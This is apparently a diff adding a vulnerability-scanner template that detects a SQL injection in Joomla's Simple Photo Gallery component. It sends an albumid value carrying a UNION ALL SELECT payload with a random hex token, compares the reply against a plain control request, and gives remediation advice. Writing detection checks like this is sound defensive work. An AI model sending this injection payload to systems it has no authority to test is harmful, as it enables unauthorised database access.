@@ -1,0 +1,95 @@
+# Joomla! Simple Photo Gallery (com_simplephotogallery) "albumid" SQL injection (no CVE)
+#
+# The images view of com_simplephotogallery pastes the albumid parameter into an SQL query, so an appended
+# UNION ALL SELECT puts attacker-chosen text in the image list.
+#
+# Detection (QoD 75, only reads), per Joomla! location (web root, /joomla):
+#   1. Control: GET <dir>/index.php?option=com_simplephotogallery&view=images&albumid=1 must not contain the
+#      random token.
+#   2. GET the same URL with albumid=1 UNION ALL SELECT NULL,NULL,0x<hex of a random token>,NULL,... appended:
+#      the decoded token in the reply proves that the database evaluated the injected UNION.
+#
+# Ported from OpenVAS/Greenbone NVT 2015/gb_joomla_simple_photo_gallery_sql_inj_03_15.nasl (GPL-2.0-only);
+# improvement: a random token and a no-injection control instead of a fixed marker.
+uid: dfcb3033-4c36-4562-8588-d94e93493096
+name: "Joomla! Simple Photo Gallery albumid parameter SQL injection"
+description: |
+  The Simple Photo Gallery component (com_simplephotogallery) for Joomla! builds an SQL query from the albumid
+  parameter of its images view without sanitising it. Under the web root and /joomla, this check first
+  requests the view with a plain albumid, then with an albumid that appends a UNION ALL SELECT returning a
+  random token written as hex digits. The finding is reported when the page contains the decoded token, which
+  can only come from the database evaluating the injected UNION; the plain request must not contain it. The
+  requests only read.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.30
+tags: [joomla, php, mysql, sqli, union, simple-photo-gallery]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let t = "nc" + rand_hex(6);
+      #{ tok: t, hex: hexstr(t) }
+    store_as: g
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["", "/joomla"]
+      var: adir
+
+  - id: init-inj
+    action: set_var
+    var_name: inj
+    var_value: {status: 0, body: ""}
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/index.php?option=com_simplephotogallery&view=images&albumid=1"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: inject
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/index.php?option=com_simplephotogallery&view=images&albumid=1%20UNION%20ALL%20SELECT%20NULL,NULL,0x{{g.hex}},NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'ctl.status > 0 && ctl.status < 500 && type_of(ctl.body) == "string" && stridx(ctl.body, g.tok) < 0'
+    store_as: inj
+
+  - id: check
+    action: script
+    code: |
+      let b = if type_of(inj.body) == "string" { inj.body } else { "" };
+      let c = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      #{ ok: inj.status > 0 && inj.status < 500 && stridx(b, g.tok) >= 0 && stridx(c, g.tok) < 0 }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Joomla! Simple Photo Gallery albumid SQL injection"
+        description: "The images view of com_simplephotogallery printed the token returned by an injected UNION ALL SELECT (sent only as hex digits), while the same request with a plain albumid did not: the albumid value reaches an SQL query unsanitised."
+        remediation: "Remove or update the Simple Photo Gallery component; if no fixed release exists, uninstall it."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{adir}}/index.php?option=com_simplephotogallery&view=images with albumid extended by a UNION ALL SELECT of 0x<hex> returned the decoded token {{g.tok}}; the plain albumid did not"
+      stop: true
